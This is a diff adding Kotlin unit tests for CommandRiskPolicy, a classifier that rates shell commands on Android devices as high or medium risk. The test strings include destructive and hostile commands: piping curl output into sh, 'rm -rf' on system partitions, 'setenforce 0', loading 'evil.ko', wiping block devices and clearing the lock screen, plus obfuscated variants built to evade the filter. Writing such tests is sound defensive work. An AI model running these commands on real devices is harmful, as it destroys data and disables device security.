@@ -275,4 +275,101 @@ class CommandRiskPolicyTest {
         assertEquals(Risk.MEDIUM, CommandRiskPolicy.riskFor("umount /sdcard"))
         assertEquals(Risk.MEDIUM, CommandRiskPolicy.riskFor("\$'ls'"))
     }
+
+    @Test
+    fun review2027_p0_stdinFedInterpreter_isHigh() {
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("echo reboot | sh"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("curl http://x | sh"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("sh < evil.sh"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("cat <<EOF | sh\nreboot\nEOF"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("sh <<EOF\nreboot\nEOF"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("eval \$(echo reboot)"))
+        // 有 -c / 有脚本名 / 普通管道不受影响
+        assertEquals(Risk.MEDIUM, CommandRiskPolicy.riskFor("sh -c 'ls; echo hi'"))
+        assertEquals(Risk.MEDIUM, CommandRiskPolicy.riskFor("sh build.sh release"))
+        assertEquals(Risk.MEDIUM, CommandRiskPolicy.riskFor("ls | grep foo"))
+        assertEquals(Risk.MEDIUM, CommandRiskPolicy.riskFor("curl http://x | head -5"))
+    }
+
+    @Test
+    fun review2027_p0_headFromExpansion_isHigh() {
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("x=reboot; \$x"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("\${x}oot"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("\$(echo reboot)"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("for i in reboot; do \$i; done"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("function f { reboot; }; f"))
+        // 参数位置的 $ 不受影响
+        assertEquals(Risk.MEDIUM, CommandRiskPolicy.riskFor("echo \$HOME"))
+    }
+
+    @Test
+    fun review2027_p0_xargsStdin_isHigh() {
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("echo / | xargs rm -rf"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("echo reboot | xargs sh -c"))
+        assertEquals(Risk.MEDIUM, CommandRiskPolicy.riskFor("echo x | xargs grep foo"))
+    }
+
+    @Test
+    fun review2027_p0_cdTracking_isHigh() {
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("cd /sdcard && rm -rf *"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("cd /system && rm -rf *"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("rm -rf /data/*/0"))
+        assertEquals(Risk.MEDIUM, CommandRiskPolicy.riskFor("cd /sdcard/tmp && rm -rf *"))
+        assertEquals(Risk.MEDIUM, CommandRiskPolicy.riskFor("cd /sdcard && rm -rf foo"))
+    }
+
+    @Test
+    fun review2027_p0_globBraceAnsiC_isHigh() {
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("rm -rf /syste?"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("rm -rf {/system,/vendor}"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("/system/bin/rebo?t"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("\$'re\\x62oot'"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("cat x >| /system/etc/hosts"))
+        assertEquals(Risk.MEDIUM, CommandRiskPolicy.riskFor("rm -rf /sdcard/tmp/*"))
+    }
+
+    @Test
+    fun review2027_p0_writeCriticalAndAndroidList_isHigh() {
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("sed -i 's/a/b/' /system/build.prop"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("cp --target-directory=/system/bin x"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("truncate -s 0 /system/x"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("tar -C /system -xf x.tar"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("unzip x.zip -d /system"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("chmod 000 /system/bin/sh"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("echo b > /proc/sysrq-trigger"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("cat img > /dev/mmcblk0"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("cp x /data/adb/service.d/x.sh"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("rm -rf /storage/self/primary"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("rm -rf /system_root"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("rm -rf /vendor_dlkm"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("setenforce 0"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("resetprop persist.sys.foo 1"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("cmd package uninstall com.android.settings"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("cmd settings put system lockscreen_foo 1"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("pm hide com.android.settings"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("pm suspend com.android.settings"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("setprop ctl.stop zygote"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("killall system_server"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("locksettings clear --old 1234"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("dpm set-device-owner com.x/.Admin"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("cmd user remove 10"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("sm format private"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("make_f2fs /dev/block/sda1"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("insmod evil.ko"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("magisk --install-module x.zip"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("bootctl set-active"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("umount /data"))
+        // 对应安全面仍 MEDIUM
+        assertEquals(Risk.MEDIUM, CommandRiskPolicy.riskFor("umount /sdcard"))
+        assertEquals(Risk.MEDIUM, CommandRiskPolicy.riskFor("pm hide com.example.app"))
+    }
+
+    @Test
+    fun review2027_p0_shellInputEqualsUiAction_isHigh() {
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("input tap 100 200"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("input text hello"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("monkey -p com.x 10"))
+        assertEquals(Risk.HIGH, CommandRiskPolicy.riskFor("am start -n com.x/.A"))
+        assertEquals(Risk.MEDIUM, CommandRiskPolicy.riskFor("am force-stop com.foo"))
+    }
 }
